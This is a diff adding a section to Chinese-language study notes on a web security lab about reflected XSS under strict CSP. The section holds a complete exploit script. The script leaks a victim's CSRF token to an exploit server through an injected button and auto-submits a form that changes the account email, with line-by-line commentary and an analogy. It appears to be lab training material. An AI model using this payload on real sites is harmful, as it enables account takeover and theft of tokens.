@@ -223,3 +223,47 @@ location = 'https://YOUR-LAB-ID.web-security-academy.net/?search=%3Cxss+id%3Dx+o
               values=javascript:alert(1):标签里的恶意代码【实际搞破坏的】
               注：因为WAF检查静态源码，这个是动态，不在他的检查范围内
           4.<text x=20 y=20>Click me</text>显示一个页面，点我，点击后触发恶意代码
+
+##关卡二十五： Reflected XSS protected by very strict CSP, with dangling markup attack【悬挂，采用一些合理手段窃取宝物】
+**攻击payload**:
+<body>
+<script>   一个假的页面自动执行JS
+// Define the URLs for the lab environment and the exploit server.
+const academyFrontend = "https://your-lab-url.net/";  靶场地址
+const exploitServer = "https://your-exploit-server.net/exploit";  你的服务器地址
+
+// Extract the CSRF token from the URL.
+const url = new URL(location);  加载代码【将代码贴出来】
+const csrf = url.searchParams.get('csrf');  找csrf 
+
+// Check if a CSRF token was found in the URL.
+if (csrf) {
+    // If a CSRF token is present, create dynamic form elements to perform the attack.
+    const form = document.createElement('form'); 表单创建
+    const email = document.createElement('input');eamil输入框
+    const token = document.createElement('input');token输入框
+
+    // Set the name and value of the CSRF token input to utilize the extracted token for bypassing security measures.
+    token.name = 'csrf';
+    token.value = csrf;把拿到的值放进去【拿到令牌】
+
+    // Configure the new email address intended to replace the user's current email.
+    email.name = 'email';
+    email.value = 'hacker@evil-user.net';篡改邮箱地址
+
+    // Set the form attributes, append the form to the document, and configure it to automatically submit.
+    form.method = 'post';请求类型
+    form.action = `${academyFrontend}my-account/change-email`;执行点
+    form.append(email);
+    form.append(token);
+    document.documentElement.append(form);拿到东西
+    form.submit();自动提交
+
+    // If no CSRF token is present, redirect the browser to a crafted URL that embeds a clickable button designed to expose or generate a CSRF token by making the user trigger a GET request
+} else {
+    location = `${academyFrontend}my-account?email=blah@blah%22%3E%3Cbutton+class=button%20formaction=${exploitServer}%20formmethod=get%20type=submit%3EClick%20me%3C/button%3E`;
+}  假按钮的设置，将token贴到URL
+</script>
+</body>
+**原理**：一个小偷发现一户人家里面有他想要的宝物【token】，于是他开始了一场布局，他在用户回家的必经之路上放了一条假消息【按钮的设置】，引导用户走他想要让他走的路【重定向】，用户在发现后立马赶回家【点击了这个按钮】，在用户冲进家门时，在他家门口【email】贴了一张带胶水的纸条，殊不知纸条另一端连着我的总部【我的服务器地址】，于是他的名牌就拖回了我的地盘【带到了我的URL里】，这时我伪造的搬家公司【自动表单的创建】，冲进他家里利用他的名牌将他的宝物拿走了【修改邮箱】
+##总结：它经历了两次的拿取，第一次设计了一个按钮将token拿到手贴到了URL，第二次利用token将邮箱改了
